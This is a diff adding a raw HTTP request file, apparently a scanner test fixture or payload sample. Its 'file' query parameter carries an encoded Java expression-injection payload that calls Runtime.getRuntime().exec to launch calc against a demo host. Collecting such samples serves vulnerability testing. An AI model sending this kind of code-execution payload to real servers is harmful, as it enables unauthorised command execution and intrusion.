@@ -1,0 +1,4 @@
+GET /a?file=p%3Djava.lang.Runtime.getRuntime().exec(%26%23x22;calc%26%23x22;) HTTP/1.1
+Host: demo.example.com
+Connection: close
+
